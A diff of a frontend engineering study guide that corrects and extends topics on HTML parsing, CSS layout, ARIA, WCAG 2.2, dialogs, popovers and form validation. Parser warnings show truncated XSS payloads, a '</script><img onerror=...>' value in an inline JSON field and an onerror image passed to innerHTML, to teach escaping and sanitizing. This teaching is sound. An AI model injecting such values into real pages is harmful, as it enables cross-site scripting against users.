-4. **The Cascade & Box Invariant (Topics 6–8):** Origin → Layers → Specificity `(A, B, C)` → Source Order resolves every rule conflict; `box-sizing: border-box` locks outer dimensions; vertical margins collapse only in normal block flow (contained by `display: flow-root`); `rem` respects user font preferences, `100dvh` adapts to mobile browser toolbars, and `clamp(rem, vw + rem, rem)` scales fluidly while preserving `200%` zoom.
+4. **The Cascade & Box Invariant (Topics 6–8):** Origin → Layers → Specificity `(A, B, C)` → Source Order resolves every rule conflict; `box-sizing: border-box` locks outer dimensions; vertical margins collapse only in normal block flow (contained by `display: flow-root`); `rem` respects user font preferences, `100dvh` adapts to mobile browser toolbars, and `clamp(rem, vw + rem, rem)` scales fluidly and still reaches `200%` text size when the maximum is at most `2.5 ×` the minimum.
 5. **The Visual & Typographic Invariant (Topics 9–10):** `oklch()` keeps perceptual lightness uniform, normal text maintains `>= 4.5 : 1` contrast, nested cards use concentric `R_outer - padding` radii, `line-height` stays unitless (`1.5–1.7`), and prose measure caps around `65ch` with `text-wrap: balance` on headings.
 6. **The Modern Layout & State Invariant (Topics 11–15):** `overflow: clip` + `align-self: start` keeps `position: sticky` working; Flexbox distributes 1D axes (`min-inline-size: 0` unlocks ellipsis truncation); CSS Grid solves 2D tracks (`minmax(0, 1fr)` prevents `<pre>` blowout and `repeat(auto-fit, minmax(min(100%, 240px), 1fr))` adapts intrinsically); `@media (width >= 48rem)` eliminates sub-pixel dead zones; and `--custom-properties` + `:focus-visible` + explicit property transitions power clean interactive states.
 
@@ -3351,14 +3861,14 @@ How the HTML5 state machine parses malformed markup, how the browser computes th
 - **`<p><div>…</div></p>` Result** `3 Sibling Nodes!` <!-- bad -->
 - **Void Elements (`<img>`, `<input>`)** `0 Children Allowed` <!-- good -->
 
-Unlike strict XML parsers that halt with a fatal syntax screen on a single unclosed tag, the **WHATWG HTML5 Parsing Specification** defines an exact **80-state Tokenizer + 23-mode Tree Construction state machine** with deterministic error recovery across every browser engine. Knowing its content-model rules prevents mysterious DOM mutations, broken CSS child selectors, and SSR hydration mismatches.
+Unlike strict XML parsers that halt with a fatal syntax screen on a single unclosed tag, the **WHATWG HTML5 Parsing Specification** defines an exact state machine (a tokenizer with 80 states, then a tree builder with 21 insertion modes) with deterministic error recovery across every browser engine. Knowing its content-model rules prevents mysterious DOM mutations, broken CSS child selectors, and SSR hydration mismatches.
 
 1. **Five Core Element Categories & Content Models:**
    - **Void Elements (`area`, `base`, `br`, `col`, `embed`, `hr`, `img`, `input`, `link`, `meta`, `source`, `track`, `wbr`):** Self-contained leaves that **can never have child nodes or closing tags**. Writing `<input>Label</input>` parses `"Label"` as a *sibling* outside `<input>` and drops `</input>`!
    - **Raw-Text & Escapable Raw-Text (`<script>`, `<style>` vs `<textarea>`, `<title>`):** Inside `<script>`, the tokenizer ignores `<div>` completely and only exits when it sees `</script>`. Inside `<textarea>`, tags are treated as literal text *while character references like `&amp;` are still decoded*.
    - **Phrasing Content (`<span>`, `<a>`, `<strong>`, `<code>`, `<img>`):** Inline-level prose tokens allowed inside `<p>`.
    - **Flow Content (`<div>`, `<section>`, `<ul>`, `<table>`, `<pre>`, plus phrasing):** General body blocks.
-   - **Interactive Content (`<a>`, `<button>`, `<input>`, `<select>`, `<details>`):** **Interactive elements must NEVER nest inside one another!** Nesting `<button>` inside `<a href>` (or `<a>` inside `<a>`) forces the parser to eject/close the outer interactive element prematurely!
+   - **Interactive Content (`<a>`, `<button>`, `<input>`, `<select>`, `<details>`):** **Interactive elements must NEVER nest inside one another!** The parser treats the cases differently. `<a>` inside `<a>` and `<button>` inside `<button>` close the outer element early, so you get two siblings. `<button>` inside `<a href>` stays nested in the DOM: the markup is invalid, no error is shown, and both controls react to one click.
 2. **Implicit Tag Closing (`<p><div>Hi</div></p>` Hydration Trap):** Because `<p>` only permits *phrasing* content, the moment the tree builder encounters `<div>` (or `<ul>`, `<table>`, `<h2>`, `<pre>`) while a `<p>` is on the stack of open elements, it **implicitly closes `</p>`** before inserting `<div>` — and when the trailing `</p>` arrives at the end, the parser synthesizes a *second* empty `<p></p>` after `<div>`!
 3. **Foster Parenting Inside `<table>` & Adoption Agency Algorithm:**
    - If stray text or a `<span>` is placed directly inside `<table>` outside `<tr>`/`<td>`, the **Foster Parenting** rule hoists that stray node *out above the entire `<table>`* in the DOM!
@@ -3426,6 +3936,12 @@ console.log(JSON.stringify(simulateParagraphParse(["<p>", "<div>", "</div>", "</
 > **Warning**
 >
 > Never embed a raw `"</script>"` string literal inside an inline `<script>` JSON payload (e.g., `window.__DATA__ = {"bio": "</script><img onerror=...>"}`)! The HTML tokenizer works at the **character level before JS parses quotes**, so `</script>` closes the script block immediately and executes the rest as live HTML XSS! Escape `<` as `\u003c` in inline JSON payloads.
+
+#### Two Parser Changes From the Last Years
+
+1. **`<select>` now accepts rich content.** The old parser threw away every tag inside `<select>` except `<option>`, `<optgroup>` and `<hr>`. The standard removed that special mode, so `<option><img ...> Germany</option>` and a `<button>` inside `<select>` stay in the DOM. Customizable selects need this (Topic 21). Older browsers still remove the tags, and only the text is left.
+2. **`<template shadowrootmode="open">` creates a shadow root while parsing.** A server can send a complete web component without JavaScript (Topic 39). It works only for HTML that the browser parses from the network, or through `setHTMLUnsafe()`. With `innerHTML` it stays a normal, inert template.
+3. **`innerHTML` never runs `<script>` tags,** but it is still dangerous: `<img src=x onerror="...">` runs. Use `textContent` for text, and a sanitizer for HTML from users (Topic 41).
 
 ### Questions
 
@@ -3555,7 +4071,7 @@ Keep `<a href>` inside `<h3>` only, expand `a::after { content: ""; position: ab
     content: "";
     position: absolute;
     inset: 0;
-    border-radius: inherit;
+    border-radius: 10px; /* `inherit` would copy the radius of the <a>, which is 0 */
 }
 
 /* Sits one layer above .card-primary-link::after inside the card */
@@ -3612,7 +4128,7 @@ console.log(JSON.parse(safePayload).name === userState.name); // true
 - **Highest Name Precedence** `aria-labelledby` <!-- great -->
 - **Toast Live Region** `aria-live="polite"` <!-- good -->
 
-Alongside the visual Render Tree, every browser builds an **Accessibility Tree** exposed to operating-system APIs (macOS NSAccessibility / VoiceOver, Windows UI Automation / NVDA & JAWS, iOS/Android TalkBack). Every node in that tree exposes four critical properties: **Role** (*what is it?*), **Accessible Name** (*what is it called?*), **State / Properties** (*expanded? checked? disabled? invalid?*), and **Value**.
+Alongside the visual Render Tree, every browser builds an **Accessibility Tree** exposed to operating-system APIs (macOS and iOS for VoiceOver, Windows UI Automation and IAccessible2 for NVDA and JAWS, Android for TalkBack). Every node in that tree exposes four critical properties: **Role** (*what is it?*), **Accessible Name** (*what is it called?*), **State / Properties** (*expanded? checked? disabled? invalid?*), and **Value**.
 
 1. **The Five Rules of ARIA (W3C Official Contract):**
    - **Rule 1:** Never use ARIA if a native HTML element already provides the semantics and behaviour (`<button>` beats `<div role="button">` every time because ARIA **never** adds `Tab` focusability or `Enter`/`Space` keyboard listeners!).
@@ -3683,6 +4199,34 @@ console.log(
 > **Warning**
 >
 > Never put `aria-hidden="true"` on a modal backdrop container that still holds focusable buttons, and never put `aria-label` on a plain `<div>` or `<span>` with no semantic `role` (`aria-label` on `role="generic"` is prohibited/ignored in ARIA 1.2!).
+
+#### WCAG 2.2: The Nine New Criteria
+
+WCAG 2.2 has been the current W3C standard since October 2023. It added nine success criteria and removed one (4.1.1 Parsing). In the European Union, accessibility rules for many consumer products and services, such as online shops and banking, have applied since 28 June 2025 (European Accessibility Act).
+
+1. **2.4.11 Focus Not Obscured (Minimum), AA:** The focused element is not completely hidden by sticky headers or banners. The AAA version is 2.4.12.
+2. **2.4.13 Focus Appearance, AAA:** Size and contrast of the focus ring.
+3. **2.5.7 Dragging Movements, AA:** Everything that works by dragging also works with single clicks or taps. A sortable list needs "Move up" and "Move down" buttons.
+4. **2.5.8 Target Size (Minimum), AA:** Targets are at least `24 × 24` CSS pixels, or have enough space around them. `44 × 44` is the older AAA value and still the better goal for touch.
+5. **3.2.6 Consistent Help, A:** Help links are in the same place on every page.
+6. **3.3.7 Redundant Entry, A:** Do not ask twice for the same information in one process.
+7. **3.3.8 Accessible Authentication (Minimum), AA:** No memory or puzzle test at login. Let password managers and paste work. 3.3.9 is the stricter AAA version.
+
+#### `ariaNotify()`: Announce Without a Live Region
+
+1. A live region must exist before its text changes, and frameworks often break that. `element.ariaNotify("Settings saved")` speaks a message directly, without any change in the DOM.
+2. It is Baseline newly available since September 2026. Keep the `role="status"` element as a fallback for older browsers.
+3. Use it for short status messages only. It shows nothing on the screen, so sighted users need their own feedback.
+
+```javascript
+function announce(message) {
+    if ("ariaNotify" in document) {
+        document.ariaNotify(message);
+        return;
+    }
+    document.querySelector("#live-announcer").textContent = message; // existing role="status" element
+}
+```
 
 ### Questions
 
@@ -3860,7 +4404,7 @@ console.log(accName.toLowerCase().startsWith(visibleText.toLowerCase())); // tru
 ### Theory
 
 - **`tabindex="0"`** `Natural DOM Tab Order` <!-- great -->
-- **`tabindex="-1"`** `JS `.focus()` Only (Out of Tab)` <!-- great -->
+- **`tabindex="-1"`** `Script focus only (out of Tab)` <!-- great -->
 - **`tabindex="1+"` (Positive)** `Hijacks Global Page Order!` <!-- bad -->
 - **Composite Widget Pattern** `1 Tab Stop + Arrow Keys` <!-- great -->
 
@@ -3911,7 +4455,7 @@ console.log(nextRovingIndex(1, 4, "End"));        // 3
 ```
 
 - **Strength — `inert` attribute replaces 80 lines of fragile manual `Tab`-key focus-trap code.** Marking `<div id="app-root" inert>` while a custom overlay is open disables focus, pointer clicks, and screen-reader traversal across the background in one native attribute.
-- **Weakness — Destroying a focused DOM node (e.g. deleting a todo item) drops `document.activeElement` back to `document.body`!** Whenever an action deletes the currently focused item, move `.focus()` explicitly to the next sibling item (or an empty-state heading with `tabindex="-1"`).
+- **Weakness — Destroying a focused DOM node (e.g. deleting a todo item) drops `document.activeElement` back to `document.body`!** Browsers remember the place, so the next `Tab` usually continues near the deleted item, but a screen reader announces nothing and arrow keys start from the wrong place. Whenever an action deletes the currently focused item, move `.focus()` explicitly to the next sibling item (or an empty-state heading with `tabindex="-1"`).
 
 > **Interview**
 >
@@ -3920,6 +4464,12 @@ console.log(nextRovingIndex(1, 4, "End"));        // 3
 > 2. Roving `tabindex` (`0` on selected tab, `-1` on inactive tabs) driven by `ArrowLeft` / `ArrowRight` / `Home` / `End`.
 > 3. `<div role="tabpanel" id="panel-id" aria-labelledby="tab-id" tabindex="0">` (with `hidden` on inactive panels).
 > 4. Zero positive `tabindex` values anywhere.
+
+#### Native Helpers That Are Starting to Arrive
+
+1. **`focusgroup` attribute:** `<div focusgroup="toolbar" aria-label="Text style">` gives a group of buttons one Tab stop and arrow-key movement, with no script. It also remembers the last focused button. Only Chromium supports it at the end of 2026 (Chrome 150), so the JavaScript version is still the one to ship.
+2. **`reading-flow` property:** A grid with `grid-auto-flow: dense` or `order` shows items in a different order than the HTML. `reading-flow: grid-rows` on the container makes `Tab` and screen readers follow the visual rows. Chromium only (Chrome 137). Do not build on it: fix the source order first.
+3. **`inert` attribute:** Works everywhere since 2023 and is the simplest way to switch off a whole area.
 
 ### Questions
 
@@ -4026,13 +4576,13 @@ console.log(JSON.stringify(computeTabStates(["overview", "metrics", "logs"], 0, 
 
 ```text
 Scenario: Users manage API keys in a list where each row has a "Revoke" button. Pressing `Enter` on "Revoke" removes that `<li>` from the DOM.
-Bug: Immediately after deletion, `document.activeElement` resets to `<body>`, forcing keyboard users to press `Tab` 25 times from the top header to reach the next API key!
+Bug: Immediately after deletion, `document.activeElement` resets to `<body>`. A screen reader says nothing or starts reading the page from the top, and `Enter` on the next key press does nothing, so users do not know where they are.
 Design the deterministic post-delete focus recovery algorithm.
 ```
 
 #### 1. Baseline: Remove `<li>` Without Re-homing Focus **Focus Drops to `<body>`**
 
-Removing the currently focused button from the DOM leaves the browser with no active focus target, resetting focus to the top of the document.
+Removing the currently focused button from the DOM leaves the page with no focused element. Chrome keeps an internal starting point, so the next `Tab` lands on the next "Revoke" button, but nothing is focused or announced until then.
 
 ```javascript
 function nextFocusAfterDeleteNaive() {
@@ -4050,8 +4600,8 @@ Before or immediately after removing index `i` from `items`: if items remain, fo
 <section aria-labelledby="keys-heading">
     <h2 id="keys-heading" tabindex="-1">Active API Keys</h2>
     <ul class="key-list">
-        <li><code>pk_live_01</code> <button type="button" data-revoke="0">Revoke</button></li>
-        <li><code>pk_live_02</code> <button type="button" data-revoke="1">Revoke</button></li>
+        <li>Billing key <button type="button" data-revoke="0" aria-label="Revoke Billing key">Revoke</button></li>
+        <li>Reports key <button type="button" data-revoke="1" aria-label="Revoke Reports key">Revoke</button></li>
     </ul>
 </section>
 ```
@@ -4079,7 +4629,7 @@ Fix both anchor jumps and keyboard Tab auto-scrolling in pure CSS.
 
 #### 1. Baseline: Uncompensated `64px` Fixed Header **Focused Controls Obscured (Fails WCAG 2.4.11)**
 
-WCAG 2.2 Success Criterion **2.4.11 (Focus Not Obscured)** fails whenever a sticky/fixed bar covers a newly focused element.
+WCAG 2.2 Success Criterion **2.4.11 Focus Not Obscured (Minimum)**, level AA, fails when a sticky/fixed bar hides a newly focused element **completely**. The stricter 2.4.12 (level AAA) allows no hidden part at all.
 
 ```html
 <header class="fixed-nav">Top Bar (64px)</header>
@@ -4148,7 +4698,7 @@ For two decades, building modals, dropdown menus, tooltips, and accordions requi
    - Multiple elements promoted to the Top Layer stack in **last-opened-on-top** order, each accompanied by its own stylable `::backdrop` pseudo-element.
 2. **Modal vs Non-Modal `<dialog>`:**
    - **`dialog.showModal()` (Modal):** Promotes `<dialog>` to the **Top Layer**, renders `dialog::backdrop`, makes the entire background document **`inert`** automatically (trapping `Tab` focus and screen readers inside the dialog), closes on `Escape` (firing `cancel` then `close`), and restores focus to the opener button when closed! Inside the dialog, `<form method="dialog">` submits a button's `value` into `dialog.returnValue` and closes the dialog with **zero JavaScript**!
-   - **`dialog.show()` (Non-Modal):** Opens in normal flow/stacking context (not Top Layer, no backdrop, background remains interactive).
+   - **`dialog.show()` (Non-Modal):** Opens as a normal `position: absolute` box in the page (not Top Layer, no backdrop, background remains interactive).
 3. **The Popover API (`popover="auto"` vs `popover="manual"`, Zero JS Needed!):**
    - `<button popovertarget="menu-1">Options</button>` + `<div id="menu-1" popover>…</div>` promotes `#menu-1` to the **Top Layer** on click with **zero JavaScript**!
    - **`popover="auto"` (default):** Provides free **light dismiss** (clicking outside or pressing `Escape` closes it) and auto-closes sibling non-nested `auto` popovers so two menus don't collide on screen.
@@ -4156,6 +4706,8 @@ For two decades, building modals, dropdown menus, tooltips, and accordions requi
 4. **Exclusive Native Accordions (`<details name="faq">` + `<summary>`):**
    - `<details>` toggles open/closed natively on click, `Enter`, and `Space`, and reveals automatically on browser Find-in-Page!
    - Giving multiple `<details name="pricing-faq">` blocks the **same `name` attribute** creates a mutually exclusive accordion group (opening one automatically closes the previously open sibling in pure HTML!).
+
+> **Diagram:** `overlay-choice` — Dialog, Popover or Details? Three Questions Are Enough. Must answer first → `<dialog>`; floats over the page → `popover`; opens in the text flow → `<details>`.
 
 ```text
 Example 1: Why the Browser Top Layer Defeats `overflow: hidden` and `z-index: 999999`
@@ -4205,6 +4757,32 @@ console.log(
 > **Warning**
 >
 > Never write `.my-dialog { display: grid; }` without `[open]`! Because author CSS beats the User-Agent rule `dialog:not([open]) { display: none; }`, an unscoped `display: grid` forces the closed dialog onto the screen permanently even before `.showModal()` is called!
+
+#### Invoker Commands: Open a Modal Without JavaScript
+
+1. `popovertarget` opens popovers. The newer pair **`commandfor`** (the target ID) and **`command`** (the action) does the same for dialogs too.
+2. Built-in commands: `show-modal`, `close`, `request-close`, `show-popover`, `hide-popover`, `toggle-popover`. `request-close` behaves like `Escape`: it first fires a `cancel` event that a script can stop.
+3. A command name that starts with two dashes is your own: `command="--rotate"` fires a `command` event on the target, and your script reads `event.command` and `event.source`.
+4. All browsers support it since December 2025 (Chrome 135, Firefox 144, Safari 26.2).
+5. **`closedby`** controls how the user can close a dialog: `closedby="any"` also closes on a click outside, `closerequest` only with `Escape` or the back gesture, `none` only through your buttons. It reached all browsers in December 2026 (Safari 27.3).
+
+```html
+<button type="button" commandfor="share-dialog" command="show-modal">Share</button>
+
+<dialog id="share-dialog" closedby="any" aria-labelledby="share-title">
+    <h2 id="share-title">Share this report</h2>
+    <button type="button" commandfor="share-dialog" command="close">Close</button>
+</dialog>
+<!-- Opens as a modal, closes with the button, Escape, or a click outside. No script. -->
+```
+
+#### More Popover and Disclosure Details
+
+1. **`popover="hint"`:** For tooltips. Opening a hint does not close an open `auto` menu, so a tooltip inside a menu does not destroy the menu. In all browsers since December 2026; older ones treat it as `manual`.
+2. **`interestfor="tip-id"`** on a button or link opens a popover on hover, keyboard focus or long press, with the correct delays. Chromium only at the end of 2026.
+3. **`hidden="until-found"`:** Hidden content that the browser can still find with `Ctrl+F` or a `#hash` link; it is revealed on a match. Chrome 102, Firefox 148, and only partly in Safari (since 26.2). An older browser treats it as normal `hidden`.
+4. **`::details-content`:** Styles the part of `<details>` that opens. Together with `interpolate-size` it animates the height (Topic 31).
+5. **`:open`:** Matches an open `<details>`, `<dialog>` or select picker. All browsers since 2026. For older browsers use `[open]`.
 
 ### Questions
 
@@ -4329,6 +4907,13 @@ An absolute child inside an `overflow: hidden` parent is sliced off at the paren
 ```
 
 ```css
+.action-popover {
+    /* The button named in popovertarget is the implicit anchor, so no anchor-name is needed (Topic 29).
+       Without position-area a popover opens in the middle of the viewport. */
+    position-area: block-end span-inline-start;
+    margin: 4px 0;
+}
+
 .action-popover:popover-open {
     display: grid;
     gap: 4px;
@@ -4405,6 +4990,72 @@ Sharing `name="arch-faq"` across sibling `<details>` turns them into an exclusiv
 }
 ```
 
+4. The Second `Escape` Deletes the Cluster
+
+```text
+Scenario: A confirm dialog is reused. The code after closing is:
+  dialog.addEventListener("close", () => { if (dialog.returnValue === "delete") deleteCluster(); });
+Test: open, click "Delete" (correct: one cluster deleted). Open again for another cluster, press Escape.
+In some browsers the second cluster is deleted too! Explain and write a safe version.
+```
+
+#### 1. Baseline: Trusting `returnValue` After `Escape` **Old Value Survives**
+
+`showModal()` does not reset `returnValue`. After the first "Delete" click the property still contains `"delete"` when the dialog opens again. By the HTML standard, closing without a new value leaves the old one in place. Tested in Chrome 159: `Escape` happens to clear it, but a click outside (`closedby="any"`), `close()` and `requestClose()` keep `"delete"`. So code that was tested only with `Escape` in Chrome is still wrong.
+
+```javascript
+// Model of the state: only a button click writes a new value
+function runDialog(state, action, escapeClears) {
+    if (action === "Escape") return escapeClears ? "" : state;
+    return action;
+}
+
+let returnValue = runDialog("", "delete", false);
+returnValue = runDialog(returnValue, "Escape", false); // behavior of the HTML standard
+console.log(returnValue === "delete"); // true  -> the wrong cluster is deleted
+```
+
+#### 2. Optimal: Reset Before Opening and Remove the Target After Closing **Safe in Every Browser**
+
+Set `returnValue = ""` before each `showModal()`, and treat only the exact value `"delete"` as consent. Keep the cluster ID in a variable that is cleared on every close. The server must check the permission again in any case.
+
+```javascript
+function setupConfirm(dialog, onConfirm) {
+    let pendingId = null;
+    dialog.addEventListener("close", () => {
+        const id = pendingId;
+        pendingId = null;
+        if (dialog.returnValue === "delete" && id !== null) onConfirm(id);
+    });
+    return (id) => {
+        pendingId = id;
+        dialog.returnValue = ""; // forget the answer from last time
+        dialog.showModal();
+    };
+}
+
+// Small stand-in for <dialog>, so the logic can run in Node.js
+const listeners = [];
+const fakeDialog = {
+    returnValue: "",
+    addEventListener: (type, fn) => listeners.push(fn),
+    showModal() {},
+    finish(value) {
+        if (value !== undefined) this.returnValue = value; // Escape passes no value
+        listeners.forEach((fn) => fn());
+    },
+};
+const deleted = [];
+const confirmDelete = setupConfirm(fakeDialog, (id) => deleted.push(id));
+confirmDelete("cluster-a");
+fakeDialog.finish("delete");
+confirmDelete("cluster-b");
+fakeDialog.finish(); // Escape
+console.log(deleted); // [ 'cluster-a' ]
+```
+
+> **Interactive animation:** `q20-stale-return-value`
+
 ---
 
 <a id="21-advanced-forms-and-validation-lifecycle"></a>
@@ -4414,20 +5065,20 @@ Sharing `name="arch-faq"` across sibling `<details>` turns them into an exclusiv
 ### Theory
 
 - **Constraint API Object** `input.validity` <!-- great -->
-- **Passkey / Password Manager Hook** `autocomplete="webauthn"` <!-- great -->
+- **Passkey / Password Manager Hook** `autocomplete="username webauthn"` <!-- great -->
 - **`setCustomValidity("")`** `Clears Error! (Non-Empty = Fail)` <!-- ok -->
 - **Client Validation Security?** `UX Only — Always Verify Server!` <!-- bad -->
 
 Production forms demand precise field-level error summaries without clunky external validation frameworks, seamless password-manager and passkey autofill, double-submit prevention, and clear HTTP/CSRF security boundaries.
 
 1. **The Native Constraint Validation Lifecycle (`ValidityState`):**
-   - Every form control maintains a live `element.validity` (`ValidityState`) object exposing boolean flags: `valueMissing` (`required`), `typeMismatch` (`type="email" | "url"`), `patternMismatch` (`pattern`), `tooShort` / `tooLong` (`minlength`/`maxlength`), `rangeUnderflow` / `rangeOverflow` (`min`/`max`), `stepMismatch` (`step`), `badInput`, `customError`, and overall `valid`.
+   - Every form control maintains a live `element.validity` (`ValidityState`) object exposing boolean flags: `valueMissing` (`required`), `typeMismatch` (`type="email" | "url"`), `patternMismatch` (`pattern`), `tooShort` / `tooLong` (`minlength`/`maxlength`, checked only after the **user** edits the value, not for a value set by HTML or script), `rangeUnderflow` / `rangeOverflow` (`min`/`max`), `stepMismatch` (`step`), `badInput`, `customError`, and overall `valid`.
    - **`setCustomValidity(message)` Trap:** Passing **any non-empty string** marks the input invalid (`validity.customError === true`). To mark the field valid again (for example, once `"Confirm Password"` matches `"Password"`), you **must call `setCustomValidity("")` with an empty string** — forgetting to clear it locks the form unsubmittable forever!
    - **Custom Accessible Error UI (`novalidate` + `checkValidity()` + `aria-invalid`):** Browser native speech-bubble popups disappear after a few seconds and cannot be styled. Adding `novalidate` on `<form>` suppresses native popups while keeping `form.checkValidity()` and `:user-invalid` active so your `submit` handler can render persistent inline `<p id="err-email">` messages linked via `aria-describedby` + `aria-invalid="true"` and move focus to the first invalid input!
 2. **Autofill & Passkey Token Precision (`autocomplete`):**
    - Password managers and OS passkeys rely on exact WHATWG `autocomplete` tokens: `username`, `current-password`, `new-password` (triggers strong password generator on signup/reset!), `one-time-code`, `cc-number`, `cc-exp`, `shipping street-address`, and `username webauthn` (conditional passkey autofill prompt!).
 3. **Form Security & Submission Semantics:**
-   - **GET vs POST:** Never use `method="get"` for passwords, tokens, or state mutations — GET serializes values into the URL query string (leaking secrets into browser history, server access logs, and `Referer` headers) and violates HTTP idempotency!
+   - **GET vs POST:** Never use `method="get"` for passwords, tokens, or state mutations — GET serializes values into the URL query string, so secrets end up in browser history, server access logs and shared links. GET must also be **safe** (it only reads): crawlers, link previews and prefetching send GET requests on their own, so a GET that deletes something will one day run without a user.
    - **`formnovalidate` on "Save Draft":** A secondary `<button type="submit" formnovalidate formaction="/drafts">Save Draft</button>` bypasses `required` validation cleanly while the primary Submit button still enforces full constraints.
 
 ```text
@@ -4458,14 +5109,16 @@ function checkValidityState(value, rules) {
         valueMissing: Boolean(rules.required && value === ""),
         typeMismatch: Boolean(rules.type === "email" && value !== "" && !/^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(value)),
         tooShort: Boolean(rules.minLength && value !== "" && value.length < rules.minLength),
-        patternMismatch: Boolean(rules.pattern && value !== "" && !new RegExp(`^${rules.pattern}$`).test(value)),
+        // Browsers compile `pattern` with the "v" flag and match the whole value
+        patternMismatch: Boolean(rules.pattern && value !== "" && !new RegExp(`^(?:${rules.pattern})$`, "v").test(value)),
         customError: Boolean(rules.customError),
     };
     state.valid = !Object.values(state).some(Boolean);
     return state;
 }
 
-console.log(JSON.stringify(checkValidityState("abc", { required: true, minLength: 8, pattern: "[a-z0-9-]+" })));
+// Under the "v" flag a literal "-" inside [...] must be escaped: "\\-" in this JS string is \- in HTML
+console.log(JSON.stringify(checkValidityState("abc", { required: true, minLength: 8, pattern: "[a-z0-9\\-]+" })));
 // {"valueMissing":false,"typeMismatch":false,"tooShort":true,"patternMismatch":false,"customError":false,"valid":false}
 ```
 
@@ -4475,6 +5128,49 @@ console.log(JSON.stringify(checkValidityState("abc", { required: true, minLength
 > **Warning**
 >
 > Never trust `maxlength`, `pattern`, `required`, or `accept=".png"` for security! Every HTML attribute can be deleted in DevTools or bypassed with a single `fetch()` / `curl` call — enforce schema validation, authentication, and CSRF verification on the server.
+
+#### Customizable `<select>`: Style the Real Control
+
+1. For years teams rebuilt `<select>` with `<div>` elements because the dropdown could not be styled, and most of these copies have broken keyboard or screen reader support.
+2. **`appearance: base-select`** on the `<select>` **and** on `::picker(select)` switches the control to a version that CSS can style completely. Keyboard control, form submission, type-ahead and the listbox role stay native.
+3. `<option>` may contain images and markup. A `<button>` with **`<selectedcontent>`** as the first child shows a copy of the chosen option in the closed state.
+4. More parts: `::picker-icon` (the arrow), `option::checkmark` (the tick), `select:open`. The picker is a Top Layer popover with an implicit anchor, so anchor positioning works on it.
+5. Support at the end of 2026: Chrome 135 and Safari 27. Firefox has it only behind a flag. This is a perfect progressive enhancement: other browsers show the normal native select with the option **text**, so make sure the text alone is enough.
+
+```html
+<label for="region">Region</label>
+<select id="region" name="region">
+    <button><selectedcontent></selectedcontent></button>
+    <option value="eu-central-1"><img src="/flags/de.svg" alt="" width="20" height="14" /> Frankfurt</option>
+    <option value="us-east-1"><img src="/flags/us.svg" alt="" width="20" height="14" /> N. Virginia</option>
+</select>
+```
+
+```css
+@supports (appearance: base-select) {
+    select,
+    ::picker(select) {
+        appearance: base-select;
+    }
+    select {
+        min-inline-size: 14rem;
+        padding: 0.5rem 0.75rem;
+        border: 1px solid #64748b;
+        border-radius: 8px;
+    }
+    ::picker(select) {
+        margin-block-start: 4px;
+        border: 1px solid #64748b;
+        border-radius: 8px;
+    }
+    option {
+        padding: 0.5rem 0.75rem;
+    }
+    option:checked {
+        font-weight: 600; /* do not rely on color alone */
+    }
+}
+```
 
 ### Questions
 
@@ -4671,6 +5367,51 @@ const s2 = tryBeginSubmit(s1.nextState);
 console.log(s1.allowNetworkCall, s2.allowNetworkCall); // true false
 ```
 
+4. The `pattern` Attribute Accepts Everything
+
+```text
+Scenario: <input name="slug" pattern="[a-z0-9-]+" required>  should allow only lowercase letters, digits and hyphens.
+In production the server receives "My Project!". The form showed no error. The same regular expression works in new RegExp("[a-z0-9-]+").
+Find the reason and fix the attribute.
+```
+
+#### 1. Baseline: Unescaped `-` in a Character Class **Invalid Pattern Is Silently Ignored**
+
+Since 2023 browsers compile `pattern` with the **`v`** flag (Unicode sets). With this flag some characters inside `[...]` must be escaped: `( ) [ ] { } / - \ |`. The pattern above is a syntax error, and the standard says that a field with an invalid pattern has **no** pattern check. The only sign is a message in the console.
+
+```javascript
+const compiles = (source, flags) => {
+    try {
+        new RegExp(source, flags);
+        return true;
+    } catch {
+        return false;
+    }
+};
+
+console.log(compiles("[a-z0-9-]+", ""));   // true   (that is why the quick test looked fine)
+console.log(compiles("[a-z0-9-]+", "v"));  // false  (this is what the browser does)
+console.log(compiles("[a-z0-9\\-]+", "v")); // true
+```
+
+#### 2. Optimal: Escape the Hyphen and Test the Whole Rule **Works With and Without `v`**
+
+The whole value must match, so you do not write `^` and `$`. Add one automated test per pattern: a pattern that stops working does not fail loudly. The server must validate again, as always.
+
+```html
+<label for="slug">Project slug</label>
+<input id="slug" name="slug" pattern="[a-z0-9\-]+" aria-describedby="slug-hint" required />
+<p id="slug-hint">Lowercase letters, digits and hyphens.</p>
+```
+
+```javascript
+// The same check that the browser performs
+const matchesPattern = (pattern, value) => new RegExp(`^(?:${pattern})$`, "v").test(value);
+
+console.log(matchesPattern("[a-z0-9\\-]+", "my-project-2")); // true
+console.log(matchesPattern("[a-z0-9\\-]+", "My Project!"));  // false
+```
+
 ---
 
 <a id="22-inline-svg-viewbox-and-styling"></a>
@@ -4692,9 +5433,10 @@ console.log(s1.allowNetworkCall, s2.allowNetworkCall); // true false
    - **`preserveAspectRatio` (default `xMidYMid meet`):** When outer CSS aspect ratio differs from `viewBox` aspect ratio, `meet` letterboxes the graphic cleanly inside the frame (like `object-fit: contain`), `slice` crops to fill (like `object-fit: cover`), and `none` stretches non-uniformly (useful for full-width section dividers).
 2. **Path Drawing Animations (`stroke-dasharray` + `stroke-dashoffset` + `pathLength="100"`):**
    - Normally, animating a check-mark or progress ring requires computing `2 * π * r` (or calling `path.getTotalLength()` in JS).
-   - Adding HTML attribute **`pathLength="100"`** on *any* `<circle>` or `<path>` normalizes its total perimeter to **`100` user units** in pure markup! Then `stroke-dasharray: 100; stroke-dashoffset: calc(100 - var(--progress));` animates `0% → 100%` path drawing with **zero JavaScript math**!
+   - Adding the SVG attribute **`pathLength="100"`** on *any* `<circle>` or `<path>` normalizes its total perimeter to **`100` user units** in pure markup! Then `stroke-dasharray: 100; stroke-dashoffset: calc(100 - var(--progress));` animates `0% → 100%` path drawing with **zero JavaScript math**!
 3. **Sprite Reuse (`<symbol>` + `<use href="#icon-id">`) & ID Collision Hazard:**
-   - Define shared icons once inside `<svg hidden><symbol id="ico-check" viewBox="0 0 24 24">…</symbol></svg>` and stamp instances via `<svg width="20" height="20" aria-hidden="true"><use href="#ico-check" /></svg>` (which instantiates an encapsulated Shadow-DOM clone inheriting `currentColor` and custom properties!).
+   - Define shared icons once inside `<svg width="0" height="0" style="position: absolute" aria-hidden="true"><symbol id="ico-check" viewBox="0 0 24 24">…</symbol></svg>` and stamp instances via `<svg width="20" height="20" aria-hidden="true"><use href="#ico-check" /></svg>` (which instantiates an encapsulated Shadow-DOM clone inheriting `currentColor` and custom properties!).
